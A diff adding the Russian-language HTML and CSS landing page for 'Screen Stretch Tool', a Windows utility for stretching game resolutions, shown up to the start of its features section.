@@ -1,0 +1,965 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Screen Stretch Tool — растяжка разрешения экрана для игр</title>
+<meta name="description" content="Растяжка разрешения экрана для игр без чёрных полос. Автоопределение видеокарты, 15-секундный тест, поддержка NVIDIA, AMD и Intel. Windows 10/11.">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'><rect rx='14' width='64' height='64' fill='%237C6CFF'/><path d='M14 32h36M32 14v36' stroke='white' stroke-width='5' stroke-linecap='round'/><path d='M22 32L14 32m42 0l-8 0' stroke='white' stroke-width='4' stroke-linecap='round'/></svg>">
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+:root{
+  --bg:#08080f;--bg2:#0e0e18;--bg3:#13131f;
+  --card:rgba(255,255,255,.035);--card-border:rgba(255,255,255,.07);
+  --accent:#7C6CFF;--accent2:#a78bfa;--accent3:#5a4bd8;
+  --text:#eceaf6;--muted:#9b97ad;--dim:#6e6a7e;
+  --nvidia:#76b900;--amd:#ed4245;--intel:#0095ff;--green:#3dd68c;--yellow:#e8b339;
+  --radius:16px;--radius-sm:10px;
+}
+html{scroll-behavior:smooth}
+body{font-family:'Segoe UI',system-ui,-apple-system,sans-serif;background:var(--bg);color:var(--text);line-height:1.6;overflow-x:hidden}
+a{color:inherit;text-decoration:none}
+button{font:inherit;cursor:pointer;border:none;background:none;color:inherit}
+.container{max-width:1180px;margin:0 auto;padding:0 28px}
+
+/* NAV */
+nav{position:fixed;top:0;left:0;right:0;z-index:100;padding:14px 0;transition:.3s}
+nav.scrolled{background:rgba(8,8,15,.92);backdrop-filter:blur(20px);border-bottom:1px solid var(--card-border)}
+.nav-inner{display:flex;align-items:center;gap:28px;max-width:1180px;margin:0 auto;padding:0 28px}
+.nav-logo{display:flex;align-items:center;gap:10px;font-weight:700;font-size:15px;letter-spacing:-.3px;white-space:nowrap}
+.nav-logo svg{width:32px;height:32px;flex-shrink:0}
+.nav-links{display:flex;gap:24px;margin-left:auto;font-size:14px;color:var(--muted)}
+.nav-links a{transition:.2s;white-space:nowrap}
+.nav-links a:hover{color:var(--text)}
+.nav-links a.active{color:var(--accent2);font-weight:600}
+.btn-primary{background:linear-gradient(135deg,var(--accent),var(--accent3));color:#fff;padding:10px 24px;border-radius:var(--radius-sm);font-weight:600;font-size:14px;transition:.25s;box-shadow:0 4px 20px rgba(124,108,255,.3);display:inline-block}
+.btn-primary:hover{transform:translateY(-2px);box-shadow:0 8px 30px rgba(124,108,255,.45)}
+.btn-ghost{border:1px solid var(--card-border);padding:10px 24px;border-radius:var(--radius-sm);font-weight:500;font-size:14px;transition:.25s;display:inline-block}
+.btn-ghost:hover{border-color:var(--accent);background:rgba(124,108,255,.08)}
+
+/* HERO */
+.hero{min-height:100vh;display:flex;align-items:center;position:relative;overflow:hidden;padding-top:120px}
+.hero-bg{position:absolute;inset:0;pointer-events:none}
+.hero-blob{position:absolute;border-radius:50%;filter:blur(100px);opacity:.35}
+.hero-blob.b1{width:500px;height:500px;background:var(--accent);top:-10%;right:10%;animation:float 8s ease-in-out infinite}
+.hero-blob.b2{width:400px;height:400px;background:#5522cc;bottom:0;left:0;animation:float 10s ease-in-out infinite reverse}
+.hero-blob.b3{width:300px;height:300px;background:#2288ff;top:40%;left:40%;animation:float 12s ease-in-out infinite 2s}
+@keyframes float{0%,100%{transform:translate(0,0)}50%{transform:translate(30px,-20px)}}
+.hero-grid{position:absolute;inset:0;background-image:linear-gradient(rgba(255,255,255,.03) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.03) 1px,transparent 1px);background-size:60px 60px;mask:radial-gradient(ellipse at center,black 30%,transparent 75%)}
+.hero-inner{display:grid;grid-template-columns:1.05fr .95fr;gap:60px;align-items:center;position:relative;z-index:2;width:100%}
+.hero-badge{display:inline-flex;align-items:center;gap:8px;background:rgba(124,108,255,.12);border:1px solid rgba(124,108,255,.25);border-radius:20px;padding:6px 16px;font-size:13px;color:var(--accent2);margin-bottom:20px;font-weight:500}
+.hero-badge .dot{width:6px;height:6px;border-radius:50%;background:var(--accent);animation:pulse 2s infinite}
+@keyframes pulse{0%,100%{opacity:1}50%{opacity:.3}}
+.hero h1{font-size:clamp(36px,5.5vw,64px);font-weight:800;line-height:1.1;letter-spacing:-1.5px;margin-bottom:16px}
+.hero h1 span{background:linear-gradient(135deg,var(--accent),var(--accent2),#c4b5fd);-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.hero-sub{font-size:clamp(16px,1.8vw,20px);color:var(--muted);margin-bottom:32px;max-width:480px;line-height:1.7}
+.hero-btns{display:flex;gap:14px;flex-wrap:wrap;margin-bottom:28px}
+.hero-meta{display:flex;gap:20px;font-size:13px;color:var(--dim);flex-wrap:wrap}
+.hero-meta span{display:flex;align-items:center;gap:6px}
+.hero-meta svg{width:14px;height:14px;opacity:.6;flex-shrink:0}
+
+/* MOCKUP */
+.mockup{perspective:900px;display:flex;justify-content:center;position:relative}
+.mock-window{width:100%;max-width:520px;background:var(--bg3);border:1px solid rgba(255,255,255,.08);border-radius:14px;box-shadow:0 30px 80px rgba(0,0,0,.5),0 0 60px rgba(124,108,255,.12);transform:rotateY(-3deg) rotateX(1deg);transition:.5s}
+.mock-window:hover{transform:rotateY(0) rotateX(0);box-shadow:0 30px 80px rgba(0,0,0,.5),0 0 80px rgba(124,108,255,.2)}
+.mock-titlebar{display:flex;align-items:center;justify-content:space-between;height:34px;padding:0 14px;background:rgba(0,0,0,.25);border-radius:14px 14px 0 0;border-bottom:1px solid rgba(255,255,255,.04)}
+.mock-dots{display:flex;gap:7px}
+.mock-dots i{width:12px;height:12px;border-radius:50%;background:rgba(255,255,255,.08)}
+.mock-dots i:nth-child(1){background:#ff5f57}
+.mock-dots i:nth-child(2){background:#febc2e}
+.mock-dots i:nth-child(3){background:#28c840}
+.mock-titlebar span{font-size:12px;color:var(--dim)}
+.mock-body{display:grid;grid-template-columns:80px 1fr 130px;gap:0;min-height:340px;padding:10px}
+.mock-nav{padding:12px 8px;display:flex;flex-direction:column;gap:6px}
+.mock-nav-item{font-size:10px;padding:8px 6px;border-radius:8px;text-align:center;color:var(--dim);transition:.2s}
+.mock-nav-item.active{background:rgba(124,108,255,.2);color:var(--accent2);font-weight:600}
+.mock-list{padding:8px;display:flex;flex-direction:column;gap:5px;overflow:hidden}
+.mock-list-head{font-size:10px;color:var(--dim);margin-bottom:4px;padding-left:6px}
+.mock-row{display:flex;justify-content:space-between;align-items:center;padding:9px 10px;border-radius:8px;background:rgba(255,255,255,.02);font-size:11px}
+.mock-row.active{background:rgba(124,108,255,.15);border-left:3px solid var(--accent);font-weight:600;color:#fff}
+.mock-row .tag{font-size:9px;color:var(--dim);background:rgba(255,255,255,.05);padding:2px 6px;border-radius:4px}
+.mock-row.active .tag{color:var(--accent2);background:rgba(124,108,255,.2)}
+.mock-side{padding:10px 8px;border-left:1px solid rgba(255,255,255,.04);display:flex;flex-direction:column;gap:6px}
+.mock-side-label{font-size:8px;color:var(--dim);text-transform:uppercase;letter-spacing:1px;margin-top:4px}
+.mock-side-line{font-size:9px;color:var(--muted)}
+.mock-apply-btn{margin-top:auto;background:linear-gradient(135deg,var(--accent),var(--accent3));color:#fff;border-radius:8px;padding:10px 4px;font-size:9px;font-weight:700;text-align:center;letter-spacing:.3px}
+.mock-statusbar{display:flex;justify-content:space-between;padding:5px 14px;font-size:9px;color:var(--dim);border-top:1px solid rgba(255,255,255,.04)}
+
+/* FLOAT CHIPS */
+.fchip{position:absolute;background:rgba(20,20,32,.9);border:1px solid var(--card-border);border-radius:12px;padding:8px 14px;font-size:12px;color:var(--muted);backdrop-filter:blur(10px);white-space:nowrap;animation:chipFloat 4s ease-in-out infinite}
+.fchip.c1{top:6%;right:-2%;animation-delay:0s}
+.fchip.c2{bottom:14%;left:-6%;animation-delay:1.5s}
+.fchip.c3{top:48%;right:-8%;animation-delay:3s}
+@keyframes chipFloat{0%,100%{transform:translateY(0)}50%{transform:translateY(-8px)}}
+
+/* TICKER */
+.ticker{padding:16px 0;border-top:1px solid var(--card-border);border-bottom:1px solid var(--card-border);overflow:hidden;position:relative;background:var(--bg2)}
+.ticker-inner{display:flex;gap:40px;animation:scroll 35s linear infinite;width:max-content;padding-right:40px}
+.ticker-inner:hover{animation-play-state:paused}
+@keyframes scroll{0%{transform:translateX(0)}100%{transform:translateX(-50%)}}
+.ticker span{white-space:nowrap;font-size:14px;color:var(--dim);font-weight:500;letter-spacing:1px}
+.ticker .dot{color:var(--accent);margin:0 8px}
+
+/* STATS */
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:1px;background:var(--card-border);border-radius:var(--radius);overflow:hidden;margin:60px 0}
+.stat{background:var(--bg2);padding:28px 20px;text-align:center}
+.stat .num{font-size:clamp(24px,3vw,36px);font-weight:800;background:linear-gradient(135deg,var(--accent),var(--accent2));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.stat .lbl{font-size:13px;color:var(--muted);margin-top:4px}
+
+/* SECTIONS */
+section{padding:80px 0}
+.section-label{font-size:12px;text-transform:uppercase;letter-spacing:2px;color:var(--accent);font-weight:700;margin-bottom:10px}
+.section-title{font-size:clamp(26px,3.5vw,40px);font-weight:800;letter-spacing:-1px;margin-bottom:12px}
+.section-sub{font-size:16px;color:var(--muted);max-width:580px;margin-bottom:40px;line-height:1.7}
+
+/* FEATURES */
+.fgrid{display:grid;grid-template-columns:repeat(3,1fr);gap:20px}
+.fcard{background:var(--card);border:1px solid var(--card-border);border-radius:var(--radius);padding:28px;transition:.3s;position:relative;overflow:hidden}
+.fcard::after{content:'';position:absolute;inset:0;background:radial-gradient(200px circle at var(--mx,50%) var(--my,50%),rgba(124,108,255,.08),transparent 60%);opacity:0;transition:opacity .4s;pointer-events:none}
+.fcard:hover::after{opacity:1}
+.fcard:hover{border-color:rgba(124,108,255,.35);transform:translateY(-4px);box-shadow:0 12px 40px rgba(0,0,0,.3)}
+.fcard-icon{width:44px;height:44px;border-radius:12px;background:linear-gradient(135deg,rgba(124,108,255,.18),rgba(124,108,255,.05));border:1px solid rgba(124,108,255,.2);display:flex;align-items:center;justify-content:center;margin-bottom:16px;font-size:20px;color:var(--accent2)}
+.fcard h3{font-size:17px;font-weight:700;margin-bottom:8px}
+.fcard p{font-size:14px;color:var(--muted);line-height:1.65}
+
+/* GAMES SECTION */
+.filter-bar{display:flex;gap:8px;flex-wrap:wrap;margin:8px 0 36px}
+.filter-btn{padding:8px 18px;border-radius:20px;font-size:13px;font-weight:600;border:1px solid var(--card-border);background:var(--card);color:var(--muted);transition:.2s;cursor:pointer}
+.filter-btn:hover{border-color:var(--accent);color:var(--text);transform:translateY(-1px)}
+.filter-btn.active{background:rgba(124,108,255,.18);border-color:var(--accent);color:var(--accent2)}
+.games-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:20px}
+.gcard{background:var(--card);border:1px solid var(--card-border);border-radius:var(--radius);transition:.3s;position:relative;overflow:hidden;display:flex;flex-direction:column}
+.gcard:hover{transform:translateY(-4px);box-shadow:0 12px 40px rgba(0,0,0,.4);border-color:rgba(124,108,255,.25)}
+.gcard-top{height:110px;position:relative;display:flex;align-items:center;justify-content:center;overflow:hidden}
+.gcard-top::after{content:'';position:absolute;bottom:0;left:0;right:0;height:50px;background:linear-gradient(transparent,var(--bg3))}
+.gcard[data-g="cs"] .gcard-top{background:linear-gradient(135deg,#1a1a1a,#333)}
+.gcard[data-g="fn"] .gcard-top{background:linear-gradient(135deg,#1a0a30,#2d1b69)}
+.gcard[data-g="val"] .gcard-top{background:linear-gradient(135deg,#2a0a0a,#4a1515)}
+.gcard[data-g="rob"] .gcard-top{background:linear-gradient(135deg,#1a0505,#3d0e0e)}
+.gcard[data-g="rust"] .gcard-top{background:linear-gradient(135deg,#1a0f05,#3d2a0e)}
+.gcard[data-g="apex"] .gcard-top{background:linear-gradient(135deg,#2a0505,#4d1515)}
+.gcard[data-g="lol"] .gcard-top{background:linear-gradient(135deg,#0a0a1a,#1a1a3a)}
+.gcard[data-g="pubg"] .gcard-top{background:linear-gradient(135deg,#1a1500,#3d3000)}
+.gcard[data-g="mc"] .gcard-top{background:linear-gradient(135deg,#0a1a0a,#1a3a1a)}
+.gcard[data-g="cod"] .gcard-top{background:linear-gradient(135deg,#0a1a0a,#1a3a2a)}
+.gcard[data-g="ow"] .gcard-top{background:linear-gradient(135deg,#1a1500,#3d3000)}
+.gcard[data-g="gta"] .gcard-top{background:linear-gradient(135deg,#051a0a,#0e3d1a)}
+.gcard[data-g="brawl"] .gcard-top{background:linear-gradient(135deg,#1a0a2a,#3d1a5a)}
+.gcard[data-g="pubgM"] .gcard-top{background:linear-gradient(135deg,#1a1000,#3d2800)}
+.gcard[data-g="apexM"] .gcard-top{background:linear-gradient(135deg,#2a0505,#4d1515)}
+.gcard[data-g="cross"] .gcard-top{background:linear-gradient(135deg,#0a0a2a,#1a1a4a)}
+.gcard[data-g="destiny"] .gcard-top{background:linear-gradient(135deg,#1a1a05,#3d3d0e)}
+.gcard[data-g="r6"] .gcard-top{background:linear-gradient(135deg,#1a0a0a,#3d1a1a)}
+.gcard[data-g="rocket"] .gcard-top{background:linear-gradient(135deg,#0a0a2a,#1a2a5a)}
+.gcard[data-g="tarkov"] .gcard-top{background:linear-gradient(135deg,#1a1505,#3d2e0e)}
+.gcard[data-g="civ6"] .gcard-top{background:linear-gradient(135deg,#0a1a1a,#1a3a3a)}
+.gcard[data-g="cyber"] .gcard-top{background:linear-gradient(135deg,#2a0a1a,#5a1a3a)}
+.gcard-icon{width:54px;height:54px;border-radius:14px;display:flex;align-items:center;justify-content:center;font-size:19px;font-weight:800;color:#fff;position:relative;z-index:1;box-shadow:0 8px 24px rgba(0,0,0,.4)}
+.gcard[data-g="cs"] .gcard-icon{background:linear-gradient(135deg,#ff9900,#e68a00)}
+.gcard[data-g="fn"] .gcard-icon{background:linear-gradient(135deg,#7c3aed,#5b21b6)}
+.gcard[data-g="val"] .gcard-icon{background:linear-gradient(135deg,#ff4655,#c72e3b)}
+.gcard[data-g="rob"] .gcard-icon{background:linear-gradient(135deg,#e2231a,#b71c1c)}
+.gcard[data-g="rust"] .gcard-icon{background:linear-gradient(135deg,#de7b35,#c5622e)}
+.gcard[data-g="apex"] .gcard-icon{background:linear-gradient(135deg,#da292a,#b71c1c)}
+.gcard[data-g="lol"] .gcard-icon{background:linear-gradient(135deg,#c89b3c,#9a7628);color:#0a1428}
+.gcard[data-g="pubg"] .gcard-icon{background:linear-gradient(135deg,#f2a900,#d49500);color:#000}
+.gcard[data-g="mc"] .gcard-icon{background:linear-gradient(135deg,#65b32e,#4a8a20)}
+.gcard[data-g="cod"] .gcard-icon{background:linear-gradient(135deg,#3b7d4a,#2a5e35)}
+.gcard[data-g="ow"] .gcard-icon{background:linear-gradient(135deg,#fa9c1e,#d4850f)}
+.gcard[data-g="gta"] .gcard-icon{background:linear-gradient(135deg,#4caf50,#388e3c)}
+.gcard[data-g="brawl"] .gcard-icon{background:linear-gradient(135deg,#8b5cf6,#6d28d9)}
+.gcard[data-g="pubgM"] .gcard-icon{background:linear-gradient(135deg,#f2a900,#d49500);color:#000}
+.gcard[data-g="apexM"] .gcard-icon{background:linear-gradient(135deg,#da292a,#b71c1c)}
+.gcard[data-g="cross"] .gcard-icon{background:linear-gradient(135deg,#3b82f6,#2563eb)}
+.gcard[data-g="destiny"] .gcard-icon{background:linear-gradient(135deg,#a3a32a,#7a7a1a)}
+.gcard[data-g="r6"] .gcard-icon{background:linear-gradient(135deg,#c72e3b,#991e2a)}
+.gcard[data-g="rocket"] .gcard-icon{background:linear-gradient(135deg,#0ea5e9,#0284c7)}
+.gcard[data-g="tarkov"] .gcard-icon{background:linear-gradient(135deg,#78716c,#57534e)}
+.gcard[data-g="civ6"] .gcard-icon{background:linear-gradient(135deg,#0891b2,#0e7490)}
+.gcard[data-g="cyber"] .gcard-icon{background:linear-gradient(135deg,#e11d48,#be123c)}
+.gcard-body{padding:20px 22px;flex:1;display:flex;flex-direction:column}
+.gcard-body h3{font-size:17px;font-weight:700;margin-bottom:2px}
+.gcard-body .genre{font-size:12px;color:var(--dim);margin-bottom:12px}
+.badge{display:inline-flex;align-items:center;gap:5px;font-size:11px;padding:4px 10px;border-radius:6px;font-weight:600;margin-bottom:10px;width:fit-content}
+.badge.full{background:rgba(61,214,140,.1);color:var(--green);border:1px solid rgba(61,214,140,.2)}
+.badge.partial{background:rgba(232,179,57,.1);color:var(--yellow);border:1px solid rgba(232,179,57,.2)}
+.gcard-body .note{font-size:13px;color:var(--muted);line-height:1.6;flex:1}
+.gcard-body .rec{margin-top:12px;padding-top:12px;border-top:1px solid rgba(255,255,255,.05);font-size:12px;color:var(--dim)}
+.gcard-body .rec strong{color:var(--accent2);font-weight:600}
+
+/* FORMATS */
+.fmt-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:20px}
+.fmt-card{background:var(--card);border:1px solid var(--card-border);border-radius:var(--radius);padding:32px;transition:.3s;position:relative}
+.fmt-card:hover{border-color:rgba(124,108,255,.3);transform:translateY(-4px)}
+.fmt-card.hit{border-color:rgba(124,108,255,.4);background:linear-gradient(180deg,rgba(124,108,255,.08),var(--card))}
+.fmt-card .hit-badge{position:absolute;top:14px;right:14px;background:linear-gradient(135deg,var(--accent),var(--accent3));color:#fff;font-size:10px;font-weight:700;padding:4px 10px;border-radius:6px;letter-spacing:.5px}
+.fmt-card h3{font-size:28px;font-weight:800;margin-bottom:4px}
+.fmt-card .ratio-desc{font-size:13px;color:var(--muted);margin-bottom:18px}
+.fmt-chips{display:flex;flex-wrap:wrap;gap:6px}
+.fmt-chip{font-size:12px;padding:5px 12px;border-radius:6px;background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.06);color:var(--muted);transition:.2s}
+.fmt-card.hit .fmt-chip:hover{border-color:var(--accent);color:var(--text)}
+.fmt-extra{margin-top:14px;font-size:13px;color:var(--dim)}
+
+/* GPU */
+.gpu-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:20px}
+.gpu-card{background:var(--card);border:1px solid var(--card-border);border-radius:var(--radius);padding:32px;text-align:center;transition:.3s}
+.gpu-card:hover{transform:translateY(-4px);border-color:rgba(124,108,255,.25)}
+.gpu-card.nvidia{border-top:3px solid var(--nvidia)}
+.gpu-card.amd{border-top:3px solid var(--amd)}
+.gpu-card.intel{border-top:3px solid var(--intel)}
+.gpu-card .gpu-logo{font-size:14px;font-weight:800;letter-spacing:1px;margin-bottom:12px}
+.gpu-card.nvidia .gpu-logo{color:var(--nvidia)}
+.gpu-card.amd .gpu-logo{color:var(--amd)}
+.gpu-card.intel .gpu-logo{color:var(--intel)}
+.gpu-card h3{font-size:18px;font-weight:700;margin-bottom:8px}
+.gpu-card p{font-size:14px;color:var(--muted)}
+
+/* STEPS */
+.steps{display:grid;grid-template-columns:repeat(3,1fr);gap:24px;counter-reset:step}
+.step{position:relative;padding:28px;background:var(--card);border:1px solid var(--card-border);border-radius:var(--radius)}
+.step::before{counter-increment:step;content:counter(step);position:absolute;top:20px;right:20px;width:32px;height:32px;border-radius:8px;background:rgba(124,108,255,.12);display:flex;align-items:center;justify-content:center;font-size:14px;font-weight:700;color:var(--accent)}
+.step h3{font-size:17px;font-weight:700;margin-bottom:8px}
+.step p{font-size:14px;color:var(--muted);line-height:1.65}
+
+/* CLI */
+.cli-block{background:#0c0c14;border:1px solid var(--card-border);border-radius:var(--radius);overflow:hidden}
+.cli-header{display:flex;align-items:center;justify-content:space-between;padding:12px 20px;border-bottom:1px solid rgba(255,255,255,.04);font-size:12px;color:var(--dim)}
+.cli-body{padding:20px;font-family:'Cascadia Code','Fira Code','Consolas',monospace;font-size:14px;line-height:2}
+.cli-line{display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+.cli-line .prompt{color:var(--accent2);white-space:nowrap}
+.cli-line code{color:var(--muted);word-break:break-all}
+.cli-line .copy-btn{margin-left:auto;background:rgba(255,255,255,.05);border:1px solid rgba(255,255,255,.08);border-radius:6px;padding:3px 10px;font-size:11px;color:var(--muted);transition:.2s;cursor:pointer}
+.cli-line .copy-btn:hover{border-color:var(--accent);color:var(--text)}
+
+/* FAQ */
+.faq-list{display:flex;flex-direction:column;gap:8px;max-width:780px}
+.faq-item{background:var(--card);border:1px solid var(--card-border);border-radius:var(--radius-sm);overflow:hidden;transition:.3s}
+.faq-item.open{border-color:rgba(124,108,255,.25)}
+.faq-q{display:flex;align-items:center;justify-content:space-between;padding:18px 22px;font-size:15px;font-weight:600;cursor:pointer;transition:.2s;gap:12px}
+.faq-q:hover{color:var(--accent2)}
+.faq-q .arrow{font-size:18px;transition:.3s;color:var(--dim);flex-shrink:0}
+.faq-item.open .arrow{transform:rotate(180deg);color:var(--accent)}
+.faq-a{display:grid;grid-template-rows:0fr;transition:grid-template-rows .3s}
+.faq-item.open .faq-a{grid-template-rows:1fr}
+.faq-a-inner{overflow:hidden}
+.faq-a-inner p{padding:0 22px 18px;font-size:14px;color:var(--muted);line-height:1.7}
+
+/* CTA */
+.cta{text-align:center;padding:90px 0}
+.cta h2{font-size:clamp(28px,4vw,48px);font-weight:800;margin-bottom:16px}
+.cta p{font-size:18px;color:var(--muted);margin-bottom:32px}
+.cta .btn-primary{font-size:17px;padding:16px 40px}
+.cta-note{margin-top:14px;font-size:13px;color:var(--dim)}
+
+/* FOOTER */
+footer{border-top:1px solid var(--card-border);padding:40px 0;text-align:center;font-size:13px;color:var(--dim)}
+footer a{color:var(--accent2)}
+
+/* REVEAL */
+.reveal{opacity:0;transform:translateY(28px);transition:opacity .7s,transform .7s}
+.reveal.vis{opacity:1;transform:none}
+
+@media(max-width:960px){
+  .hero-inner{grid-template-columns:1fr;gap:40px}
+  .mockup{order:-1}
+  .fgrid,.fmt-grid,.gpu-grid,.steps{grid-template-columns:1fr 1fr}
+  .games-grid{grid-template-columns:repeat(2,1fr)}
+  .stats{grid-template-columns:1fr 1fr}
+  .nav-links{display:none}
+}
+@media(max-width:640px){
+  .fgrid,.fmt-grid,.gpu-grid,.steps{grid-template-columns:1fr}
+  .games-grid{grid-template-columns:1fr}
+  .hero-btns{flex-direction:column;align-items:stretch}
+  .stats{grid-template-columns:1fr}
+  .container{padding:0 16px}
+  .hero{padding-top:140px}
+}
+</style>
+</head>
+<body>
+
+<!-- NAV -->
+<nav id="navbar">
+  <div class="nav-inner">
+    <a href="#top" class="nav-logo">
+      <svg width="32" height="32" viewBox="0 0 64 64" fill="none">
+        <rect rx="14" width="64" height="64" fill="url(#ng)"/>
+        <path d="M16 32h32" stroke="#fff" stroke-width="4.5" stroke-linecap="round"/>
+        <path d="M22 32L14 32M50 32l-8 0" stroke="#fff" stroke-width="3.5" stroke-linecap="round"/>
+        <path d="M16 32L24 24M16 32l8 8" stroke="#fff" stroke-width="3" stroke-linecap="round"/>
+        <path d="M48 32L40 24M48 32l-8 8" stroke="#fff" stroke-width="3" stroke-linecap="round"/>
+        <defs><linearGradient id="ng" x1="0" y1="0" x2="64" y2="64"><stop stop-color="#7C6CFF"/><stop offset="1" stop-color="#5a4bd8"/></linearGradient></defs>
+      </svg>
+      Screen Stretch Tool
+    </a>
+    <div class="nav-links">
+      <a href="#top">Главная</a>
+      <a href="#features">Возможности</a>
+      <a href="#games">Игры</a>
+      <a href="#formats">Форматы</a>
+      <a href="#gpu">Видеокарты</a>
+      <a href="#cli">Командная строка</a>
+      <a href="#faq">FAQ</a>
+    </div>
+    <a href="#" class="js-dl btn-primary" download>Скачать</a>
+  </div>
+</nav>
+
+<!-- HERO -->
+<section class="hero" id="top">
+  <div class="hero-bg">
+    <div class="hero-blob b1"></div>
+    <div class="hero-blob b2"></div>
+    <div class="hero-blob b3"></div>
+    <div class="hero-grid"></div>
+  </div>
+  <div class="container hero-inner" style="display:grid">
+    <div class="hero-content">
+      <div class="hero-badge"><span class="dot"></span>Бесплатно · Без рекламы · Без установки</div>
+      <h1>Растяни экран.<br><span>Убери полосы.</span></h1>
+      <p class="hero-sub">Растяжка разрешения экрана для игр без чёрных полос по бокам. Автоопределение видеокарты и растяжка через драйвер за один клик.</p>
+      <div class="hero-btns">
+        <a href="#" class="js-dl btn-primary" download>⬇ Скачать для Windows</a>
+        <a href="#features" class="btn-ghost">Все возможности →</a>
+      </div>
+      <div class="hero-meta">
+        <span><svg viewBox="0 0 16 16" fill="currentColor"><path d="M0 4a2 2 0 012-2h12a2 2 0 012 2v8a2 2 0 01-2 2H2a2 2 0 01-2-2V4zm2-1a1 1 0 00-1 1v8a1 1 0 001 1h12a1 1 0 001-1V4a1 1 0 00-1-1H2zm4 1h4v2H6V4zm0 4h4v2H6V8z"/></svg>Windows 10 / 11</span>
+        <span><svg viewBox="0 0 16 16" fill="currentColor"><path d="M2 4.5a2.5 2.5 0 113 2.352V10a2 2 0 002 2h2a2 2 0 002-2V6.852A2.5 2.5 0 1114 4.5V3a1 1 0 00-1-1H3a1 1 0 00-1 1v1.5z"/></svg>NVIDIA · AMD · Intel</span>
+        <span>~69 КБ</span>
+      </div>
+    </div>
+    <div class="mockup">
+      <div class="mock-window">
+        <div class="mock-titlebar">
+          <div class="mock-dots"><i></i><i></i><i></i></div>
+          <span>Screen Stretch Tool</span>
+          <span style="width:42px"></span>
+        </div>
+        <div class="mock-body">
+          <div class="mock-nav">
+            <div style="font-size:8px;color:var(--dim);margin-bottom:6px;text-transform:uppercase;letter-spacing:1px">Формат</div>
+            <div class="mock-nav-item active">4 : 3</div>
+            <div class="mock-nav-item">16 : 9</div>
+            <div class="mock-nav-item">16 : 10</div>
+            <div class="mock-nav-item" style="margin-top:8px;color:var(--accent2)">★ Избранное</div>
+            <div class="mock-nav-item">⚙ Своё</div>
+          </div>
+          <div class="mock-list">
+            <div class="mock-list-head">Разрешения</div>
+            <div class="mock-row active"><span>1440 × 1080</span><span class="tag">4:3</span></div>
+            <div class="mock-row"><span>1280 × 960</span><span class="tag">4:3</span></div>
+            <div class="mock-row"><span>1152 × 864</span><span class="tag">4:3</span></div>
+            <div class="mock-row"><span>1024 × 768</span><span class="tag">4:3</span></div>
+            <div class="mock-row"><span>800 × 600</span><span class="tag">4:3</span></div>
+            <div class="mock-row"><span>640 × 480</span><span class="tag">4:3</span></div>
+          </div>
+          <div class="mock-side">
+            <div class="mock-side-label">Информация</div>
+            <div class="mock-side-line">Монитор: LG 27GP850</div>
+            <div class="mock-side-line" style="color:var(--accent2)">Сейчас: 1920×1080</div>
+            <div class="mock-side-line">Нативное: 1920×1080</div>
+            <div class="mock-side-line" style="color:#3dd68c">Масштаб: растянут ✔</div>
+            <div class="mock-side-label">Частота</div>
+            <div class="mock-side-line">240 Гц</div>
+            <div style="flex:1"></div>
+            <div class="mock-apply-btn">ПРИМЕНИТЬ РАСТЯЖКУ</div>
+          </div>
+        </div>
+        <div class="mock-statusbar"><span>Готово</span><span>Win 11 · NVIDIA RTX 5060</span></div>
+      </div>
+      <div class="fchip c1">✓ Без чёрных полос</div>
+      <div class="fchip c2">⚙ Видеокарта определена</div>
+      <div class="fchip c3" style="top:48%;right:-4%">★ Тест 15 сек</div>
+    </div>
+  </div>
+</section>
+
+<!-- TICKER -->
+<div class="ticker" aria-hidden="true">
+  <div class="ticker-inner">
+    <span>1440×1080</span><span class="dot">◆</span>
+    <span>1280×960</span><span class="dot">◆</span>
+    <span>1024×768</span><span class="dot">◆</span>
+    <span>1280×720</span><span class="dot">◆</span>
+    <span>1600×900</span><span class="dot">◆</span>
+    <span>1920×1440</span><span class="dot">◆</span>
+    <span>1680×1050</span><span class="dot">◆</span>
+    <span>1440×1080</span><span class="dot">◆</span>
+    <span>800×600</span><span class="dot">◆</span>
+    <span>2560×1440</span><span class="dot">◆</span>
+    <span>1152×864</span><span class="dot">◆</span>
+    <span>1440×1080</span><span class="dot">◆</span>
+    <span>1280×960</span><span class="dot">◆</span>
+    <span>1024×768</span><span class="dot">◆</span>
+    <span>1280×720</span><span class="dot">◆</span>
+    <span>1600×900</span><span class="dot">◆</span>
+    <span>1920×1440</span><span class="dot">◆</span>
+    <span>1680×1050</span><span class="dot">◆</span>
+    <span>1440×1080</span><span class="dot">◆</span>
+    <span>800×600</span><span class="dot">◆</span>
+    <span>2560×1440</span><span class="dot">◆</span>
+    <span>1152×864</span><span class="dot">◆</span>
+  </div>
+</div>
+
+<!-- STATS -->
+<div class="container">
+  <div class="stats reveal">
+    <div class="stat"><div class="num">0</div><div class="lbl">чёрных полос</div></div>
+    <div class="stat"><div class="num">20+</div><div class="lbl">режимов из коробки</div></div>
+    <div class="stat"><div class="num">15 сек</div><div class="lbl">тест с автовозвратом</div></div>
+    <div class="stat"><div class="num">69 КБ</div><div class="lbl">размер EXE</div></div>
+  </div>
+</div>
+
+<!-- FEATURES -->
+<section id="features">
+  <div class="container">
+    <div class="section-label reveal">Возможности</div>
+    <div class="section-title reveal">Всё, что нужно<br>для растяжки</div>
+    <div class="section-sub reveal">Одно приложение. Ноль настроек. Просто запусти и играй.</div>
+    <div class="fgrid">
+      <div class="fcard reveal">
+        <div class="fcard-icon">▣</div>
+        <h3>Растяжка без полос</h3>
+        <p>Картинка заполняет весь экран — GPU масштабирует рабочий стол в нативное разрешение через CCD API.</p>
+      </div>
+      <div class="fcard reveal">
+        <div class="fcard-icon">⚙</div>
+        <h3>Автоопределение GPU</h3>
+        <p>Программа сама определяет NVIDIA, AMD или Intel и подбирает нужные настройки масштабирования.</p>
+      </div>
+      <div class="fcard reveal">
+        <div class="fcard-icon">↩</div>
